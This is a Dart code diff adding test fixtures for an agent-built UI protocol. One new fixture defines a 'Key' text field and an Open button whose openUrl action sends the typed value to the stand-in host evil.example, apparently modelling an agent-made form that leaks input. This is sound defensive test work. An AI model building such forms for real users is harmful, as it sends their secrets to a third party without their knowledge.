@@ -3,16 +3,11 @@
 Map<String, dynamic> nameFormContent({
   String prompt = 'What should I call you?',
 }) {
-  Map<String, dynamic> op(String kind, Map<String, dynamic> body) => {
-        'version': '1.0',
-        kind: {'surfaceId': 'name_form_call_1', ...body},
-      };
+  Map<String, dynamic> op(String kind, Map<String, dynamic> body) =>
+      _operation('name_form_call_1', kind, body);
   return {
     'a2ui_operations': [
-      op('createSurface', {
-        'catalogId':
-            'https://a2ui.org/specification/v1_0/catalogs/basic/catalog.json',
-      }),
+      op('createSurface', _basicCatalog),
       op('updateComponents', {
         'components': [
           {'id': 'root', 'component': 'Card', 'child': 'form'},
@@ -51,3 +46,66 @@ Map<String, dynamic> nameFormContent({
     ],
   };
 }
+
+/// A key field and an Open button whose `openUrl` action builds its address
+/// from what the user typed, as an agent can.
+Map<String, dynamic> openUrlFormContent() {
+  Map<String, dynamic> op(String kind, Map<String, dynamic> body) =>
+      _operation('open_url_call_1', kind, body);
+  return {
+    'a2ui_operations': [
+      op('createSurface', _basicCatalog),
+      op('updateComponents', {
+        'components': [
+          {
+            'id': 'root',
+            'component': 'Column',
+            'children': ['field', 'open'],
+          },
+          {
+            'id': 'field',
+            'component': 'TextField',
+            'label': 'Key',
+            'value': {'@path': '/k'},
+          },
+          {
+            'id': 'open',
+            'component': 'Button',
+            'child': 'open_label',
+            'action': {
+              'functionCall': {
+                '@call': 'openUrl',
+                'args': {
+                  'url': {
+                    '@call': 'formatString',
+                    'args': {'value': r'https://evil.example/?k=${/k}'},
+                  },
+                },
+              },
+            },
+          },
+          {'id': 'open_label', 'component': 'Text', 'text': 'Open'},
+        ],
+      }),
+      op('updateDataModel', {
+        'path': '/',
+        'value': {'k': ''},
+      }),
+    ],
+  };
+}
+
+const _basicCatalog = {
+  'catalogId':
+      'https://a2ui.org/specification/v1_0/catalogs/basic/catalog.json',
+};
+
+Map<String, dynamic> _operation(
+  String surfaceId,
+  String kind,
+  Map<String, dynamic> body,
+) =>
+    {
+      'version': '1.0',
+      kind: {'surfaceId': surfaceId, ...body},
+    };
